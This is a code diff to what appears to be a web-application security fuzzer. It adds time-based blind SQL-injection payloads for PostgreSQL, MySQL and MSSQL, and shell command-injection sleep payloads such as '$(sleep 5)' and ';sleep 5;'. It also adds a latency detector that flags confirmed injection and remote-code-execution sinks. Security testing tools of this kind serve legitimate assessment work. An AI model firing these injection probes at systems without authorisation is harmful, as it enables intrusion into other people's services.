@@ -2898,6 +2898,31 @@ _FUZZ_PROBES: tuple[dict[str, Any], ...] = (
     # WAF-evading SQLi arithmetic & string concat probes
     {"vulnerability": "sqli", "payload": "1' AND 2>1-- -", "desc": "WAF-evading boolean SQLi"},
     {"vulnerability": "sqli", "payload": "' || '' || '", "desc": "SQL string concat probe"},
+    # Time-based Blind SQL Injection probes (multi-dialect)
+    {
+        "vulnerability": "sqli",
+        "payload": "1' AND (SELECT 1 FROM (SELECT(PG_SLEEP(5)))a)--",
+        "desc": "PostgreSQL time-based blind sleep probe (5s)",
+        "delay_seconds": 5,
+    },
+    {
+        "vulnerability": "sqli",
+        "payload": "1' AND SLEEP(5)-- -",
+        "desc": "MySQL/MariaDB time-based blind sleep probe (5s)",
+        "delay_seconds": 5,
+    },
+    {
+        "vulnerability": "sqli",
+        "payload": "1';WAITFOR DELAY '0:0:5'--",
+        "desc": "MSSQL time-based blind delay probe (5s)",
+        "delay_seconds": 5,
+    },
+    {
+        "vulnerability": "sqli",
+        "payload": "1 AND SLEEP(5)",
+        "desc": "Numeric time-based blind sleep probe (5s)",
+        "delay_seconds": 5,
+    },
     # Additional polymorphic SSTI probes
     {"vulnerability": "ssti", "payload": "{{7*7}}", "desc": "Jinja2/Twig math 7*7 (49)"},
     {"vulnerability": "ssti", "payload": "${7*7}", "desc": "EL/Freemarker math 7*7 (49)"},
@@ -2938,6 +2963,31 @@ _FUZZ_PROBES: tuple[dict[str, Any], ...] = (
         "vulnerability": "cmd_injection",
         "payload": "--version",
         "desc": "CLI argument version probe",
+    },
+    # Time-based Blind Command Injection probes
+    {
+        "vulnerability": "cmd_injection",
+        "payload": ";sleep 5;",
+        "desc": "Semicolon time-based blind sleep probe (5s)",
+        "delay_seconds": 5,
+    },
+    {
+        "vulnerability": "cmd_injection",
+        "payload": "|sleep 5",
+        "desc": "Pipe time-based blind sleep probe (5s)",
+        "delay_seconds": 5,
+    },
+    {
+        "vulnerability": "cmd_injection",
+        "payload": "$(sleep 5)",
+        "desc": "Subshell time-based blind sleep probe (5s)",
+        "delay_seconds": 5,
+    },
+    {
+        "vulnerability": "cmd_injection",
+        "payload": "%0asleep 5%0a",
+        "desc": "Newline time-based blind sleep probe (5s)",
+        "delay_seconds": 5,
     },
     # Out-of-the-Box XSS Probes (Attribute breakouts, JS strings, Prototype pollution, mXSS)
     {
@@ -3479,11 +3529,59 @@ def _detect_boolean_blind_sqli(
     return None
 
 
+def _detect_time_based_blind_injection(
+    probe_results: list[dict[str, Any]],
+    base_elapsed_ms: int,
+    request_id: str,
+) -> list[dict[str, Any]]:
+    """Detect time-based blind SQLi or command injection from latency differentials."""
+    anomalies: list[dict[str, Any]] = []
+    non_delay_times = [
+        int(x.get("elapsed_ms") or 0)
+        for x in probe_results
+        if not (x.get("probe") or {}).get("delay_seconds")
+    ]
+    effective_base_ms = (
+        sum(non_delay_times) / len(non_delay_times)
+        if non_delay_times
+        else max(base_elapsed_ms, 100)
+    )
+
+    for item in probe_results:
+        probe = item.get("probe") or {}
+        delay_sec = probe.get("delay_seconds")
+        if not delay_sec or delay_sec <= 0:
+            continue
+
+        elapsed = int(item.get("elapsed_ms") or 0)
+        expected_min_ms = int(delay_sec * 1000 * 0.75)  # e.g., 3750ms for 5s delay
+
+        if elapsed >= expected_min_ms and (elapsed - effective_base_ms) >= 2500:
+            v_class = str(probe.get("vulnerability") or "sqli")
+            anomalies.append(
+                {
+                    "vulnerability_class": f"time_based_{v_class}",
+                    "confidence": "high",
+                    "payload": str(probe.get("payload") or ""),
+                    "request_id": str(item.get("request_id") or request_id),
+                    "indicator": (
+                        f"Time-based blind {v_class.upper()} confirmed: probe elapsed "
+                        f"{elapsed}ms (baseline ~{int(effective_base_ms)}ms, expected >= {expected_min_ms}ms) "
+                        f"using payload: {probe.get('payload')}"
+                    ),
+                    "elapsed_ms": elapsed,
+                    "baseline_ms": int(effective_base_ms),
+                }
+            )
+    return anomalies
+
+
 def _extract_fuzz_anomalies(
     probe_results: list[dict[str, Any]],
     base_status: int,
     base_body: str,
     request_id: str,
+    base_elapsed_ms: int = 0,
 ) -> list[dict[str, Any]]:
     """Detect injection anomalies and error disclosures from fuzzing probe results."""
     anomalies: list[dict[str, Any]] = []
@@ -3493,6 +3591,9 @@ def _extract_fuzz_anomalies(
     bool_sqli = _detect_boolean_blind_sqli(probe_results, base_status, request_id)
     if bool_sqli:
         anomalies.append(bool_sqli)
+
+    time_blind = _detect_time_based_blind_injection(probe_results, base_elapsed_ms, request_id)
+    anomalies.extend(time_blind)
 
     return anomalies
 
@@ -3618,6 +3719,21 @@ async def fuzz_parameter(
         target_vulns = _resolve_target_vulns(vulnerability_classes)
         active_probes = [dict(p) for p in _FUZZ_PROBES if p["vulnerability"] in target_vulns]
 
+        # Auto-detect parameter location if "auto" or if default "query" targets a JSON/form endpoint
+        effective_loc = parameter_location.lower().strip()
+        if effective_loc in ("auto", "query"):
+            hdrs = {str(k).lower(): str(v).lower() for k, v in (components.get("headers") or {}).items()}
+            ct = hdrs.get("content-type", "")
+            raw_body = str(components.get("body") or "").strip()
+            if "application/json" in ct or (raw_body.startswith("{") and raw_body.endswith("}")):
+                if effective_loc == "auto" or (effective_loc == "query" and parameter_name not in full_url):
+                    effective_loc = "json"
+            elif "application/x-www-form-urlencoded" in ct or "multipart/form-data" in ct:
+                if effective_loc == "auto" or (effective_loc == "query" and parameter_name not in full_url):
+                    effective_loc = "body"
+            elif effective_loc == "auto":
+                effective_loc = "query"
+
         oob_token: str | None = None
         oob_url: str | None = None
         if target_vulns & {"cmd_injection", "ssti", "ssrf"}:
@@ -3653,7 +3769,7 @@ async def fuzz_parameter(
 
         probe_results: list[dict[str, Any]] = []
         for probe_item in active_probes:
-            mods = _build_probe_mods(parameter_name, parameter_location, probe_item["payload"])
+            mods = _build_probe_mods(parameter_name, effective_loc, probe_item["payload"])
             modified = caido_api.apply_modifications(components, mods, full_url)
             conn, raw_bytes = caido_api.build_raw_request(
                 method=modified["method"],
@@ -3687,6 +3803,7 @@ async def fuzz_parameter(
             base_status=base_status,
             base_body=base_body,
             request_id=request_id,
+            base_elapsed_ms=baseline_parsed.get("elapsed_ms", 0),
         )
 
         if oob_token:
@@ -3741,6 +3858,22 @@ async def fuzz_parameter(
                     value=parameter_name,
                     source_surface=f"Request {anom_req_id} parameter '{parameter_name}'",
                     description=f"CSPT sink on '{parameter_name}': {ind}",
+                    http_exchange_id=anom_req_id,
+                )
+            elif vclass in ("time_based_sqli", "sqli"):
+                add_primitive(
+                    primitive_type="sqli_endpoint",
+                    value=payload_val,
+                    source_surface=f"Request {anom_req_id} parameter '{parameter_name}'",
+                    description=f"SQL Injection on '{parameter_name}': {ind}",
+                    http_exchange_id=anom_req_id,
+                )
+            elif vclass in ("time_based_cmd_injection", "cmd_injection"):
+                add_primitive(
+                    primitive_type="rce_sink",
+                    value=payload_val,
+                    source_surface=f"Request {anom_req_id} parameter '{parameter_name}'",
+                    description=f"Command Injection / RCE on '{parameter_name}': {ind}",
                     http_exchange_id=anom_req_id,
                 )
 
